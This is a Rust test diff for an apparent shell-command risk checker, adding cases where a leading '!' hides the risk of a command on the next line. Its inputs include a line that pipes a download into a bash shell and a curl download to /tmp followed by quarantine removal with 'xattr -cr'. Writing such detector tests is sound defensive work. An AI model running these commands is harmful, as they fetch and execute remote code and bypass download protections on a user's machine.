@@ -5557,6 +5557,30 @@ fn a_command_after_an_assignment_and_a_redirect_behind_a_negation_is_read() {
     let report = check(&missed);
     assert_eq!(report.code(), 10, "{missed:?}: {report:?}");
     assert!(has(&report, "partial"), "{missed:?}");
+    // Known misses of the same kind, pinned too. What the command in that
+    // line sets for the lines after it is not carried over to them: the input
+    // that an `exec` sets for a shell on the next line, and the file that a
+    // download writes and the next line takes out of quarantine. With no `!`
+    // each reads High risk.
+    for (plain, id) in [
+        (
+            format!("VAR=1 2>/dev/null exec < <({download})\nbash"),
+            "remote-shell",
+        ),
+        (
+            "VAR=1 2>/dev/null curl -o /tmp/x https://get.invalid/x\nxattr -cr /tmp/x".to_owned(),
+            "quarantine-removal-download",
+        ),
+    ] {
+        let alone = check(&plain);
+        assert_eq!(alone.code(), 11, "{plain:?}: {alone:?}");
+        assert!(has(&alone, id), "{plain:?}: {alone:?}");
+        let missed = format!("! {plain}");
+        let report = check(&missed);
+        assert_eq!(report.code(), 10, "{missed:?}: {report:?}");
+        assert!(has(&report, "partial"), "{missed:?}");
+        assert!(!has(&report, id), "{missed:?}: {report:?}");
+    }
 }
 
 #[test]
